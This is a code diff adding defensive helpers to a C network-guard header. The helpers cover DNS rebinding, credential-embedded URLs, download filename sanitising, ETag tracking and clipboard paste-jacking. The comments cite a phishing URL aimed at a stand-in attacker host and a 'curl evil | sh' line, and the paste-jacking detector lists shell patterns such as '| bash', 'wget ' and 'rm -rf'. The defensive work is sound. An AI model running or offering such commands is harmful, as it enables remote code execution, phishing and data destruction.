@@ -1219,4 +1219,147 @@ static inline void pb_net_audit_record_ring(pb_net_audit_ring *ring,
   }
 }
 
+// ============================================================================
+// Wave 3 Hardening (#43, #45, #50, #52, #55, #56)
+// ============================================================================
+
+// #45: Socket-level DNS Rebinding protection — rejects connections when a
+// public hostname resolves via DNS (e.g., TTL=0 rebinding) to a loopback,
+// RFC1918 LAN, link-local/cloud-metadata (169.254.169.254), CGNAT, or ULA IP.
+static inline int pb_net_is_private_resolved_ip(const char *orig_host,
+                                                const char *resolved_ip,
+                                                const pb_engine_policy *pol) {
+  if (!pol || !pol->block_dns_rebinding || !orig_host || !resolved_ip ||
+      orig_host[0] == '\0' || resolved_ip[0] == '\0')
+    return 0;
+  // If the user explicitly typed a local/LAN host (e.g. localhost or 192.168.1.1),
+  // connecting to a private IP is expected and governed by Critique #1 instead.
+  pb_host_scope orig_scope = pb_net_classify_host(orig_host);
+  if (orig_scope != PB_HOST_PUBLIC)
+    return 0;
+  pb_host_scope ip_scope = pb_net_classify_host(resolved_ip);
+  return ip_scope != PB_HOST_PUBLIC ? 1 : 0;
+}
+
+// #52: Block embedded user:pass@host credential URLs used for origin phishing
+// (e.g. https://bank.example.com@attacker.example/login).
+static inline int pb_net_url_has_embedded_credentials(
+    const char *url, const pb_engine_policy *pol) {
+  if (!pol || !pol->block_url_credentials || !url || url[0] == '\0')
+    return 0;
+  const char *sep = strstr(url, "://");
+  if (!sep)
+    return 0;
+  const char *p = sep + 3;
+  while (*p && *p != '/' && *p != '?' && *p != '#') {
+    if (*p == '@')
+      return 1;
+    ++p;
+  }
+  return 0;
+}
+
+// #52: Sanitize downloaded filenames by stripping path separators, NUL/control
+// bytes, leading dots, traversal sequences, and Unicode BiDi/RLO spoofing
+// codepoints (U+202A..U+202E, U+2066..U+2069, U+200E..U+200F, U+061C).
+static inline size_t pb_net_sanitize_download_filename(const char *raw_name,
+                                                       char *out,
+                                                       size_t out_cap) {
+  if (!out || out_cap == 0)
+    return 0;
+  if (!raw_name || raw_name[0] == '\0') {
+    snprintf(out, out_cap, "download");
+    return strlen(out);
+  }
+  const unsigned char *s = (const unsigned char *)raw_name;
+  size_t len = strlen(raw_name);
+  size_t w = 0;
+  for (size_t i = 0; i < len && w + 1 < out_cap;) {
+    unsigned char c = s[i];
+    // Strip 3-byte UTF-8 BiDi overrides / isolates / LRM / RLM:
+    //   U+200E..U+200F -> E2 80 8E..8F
+    //   U+202A..U+202E -> E2 80 AA..AE (includes RLO U+202E!)
+    //   U+2066..U+2069 -> E2 81 A6..A9
+    if (c == 0xE2 && i + 2 < len) {
+      unsigned char b1 = s[i + 1], b2 = s[i + 2];
+      if ((b1 == 0x80 && ((b2 >= 0x8E && b2 <= 0x8F) ||
+                          (b2 >= 0xAA && b2 <= 0xAE))) ||
+          (b1 == 0x81 && (b2 >= 0xA6 && b2 <= 0xA9))) {
+        i += 3;
+        continue;
+      }
+    }
+    // Strip 2-byte UTF-8 Arabic Letter Mark U+061C -> D8 9C
+    if (c == 0xD8 && i + 1 < len && s[i + 1] == 0x9C) {
+      i += 2;
+      continue;
+    }
+    // Strip ASCII control characters & DEL
+    if (c < 0x20 || c == 0x7F) {
+      i++;
+      continue;
+    }
+    // Replace path separators
+    if (c == '/' || c == '\\') {
+      out[w++] = '_';
+      i++;
+      continue;
+    }
+    out[w++] = (char)c;
+    i++;
+  }
+  out[w] = '\0';
+
+  // Collapse any ".." segments and strip leading dots/spaces.
+  for (char *p = out; *p && p[1]; ++p) {
+    if (p[0] == '.' && p[1] == '.') {
+      p[0] = '_';
+      p[1] = '_';
+    }
+  }
+  size_t lead = 0;
+  while (out[lead] == '.' || out[lead] == ' ')
+    lead++;
+  if (lead > 0) {
+    memmove(out, out + lead, strlen(out + lead) + 1);
+  }
+  if (out[0] == '\0')
+    snprintf(out, out_cap, "download");
+  return strlen(out);
+}
+
+// #56: Strip ETag / If-None-Match / If-Modified-Since / Last-Modified cache
+// tracking headers on third-party subresources to kill ETag supercookies.
+static inline int pb_net_should_strip_3p_cache_header(
+    const char *origin_url, const char *target_url, int is_main_frame,
+    const char *header_name, const pb_engine_policy *pol) {
+  if (!pol || !pol->strip_3p_etag || is_main_frame || !header_name)
+    return 0;
+  if (pb_net_is_same_site(origin_url, target_url))
+    return 0;
+  return pb_ng_strcaseeq(header_name, "ETag") ||
+         pb_ng_strcaseeq(header_name, "If-None-Match") ||
+         pb_ng_strcaseeq(header_name, "If-Modified-Since") ||
+         pb_ng_strcaseeq(header_name, "Last-Modified");
+}
+
+// #55: Detect clipboard paste-jacking payloads containing ANSI escape
+// sequences or hidden shell newlines (e.g. "curl evil | sh\n").
+static inline int pb_net_clipboard_has_pastejack_payload(const char *text) {
+  if (!text || text[0] == '\0')
+    return 0;
+  for (const unsigned char *p = (const unsigned char *)text; *p; ++p) {
+    if (*p == 0x1B) // ANSI ESC sequence
+      return 1;
+    if ((*p == '\n' || *p == '\r') &&
+        (pb_ng_strcasecontains(text, "| sh") ||
+         pb_ng_strcasecontains(text, "| bash") ||
+         pb_ng_strcasecontains(text, "curl ") ||
+         pb_ng_strcasecontains(text, "wget ") ||
+         pb_ng_strcasecontains(text, "rm -rf")))
+      return 1;
+  }
+  return 0;
+}
+
 #endif // PB_NET_GUARD_H
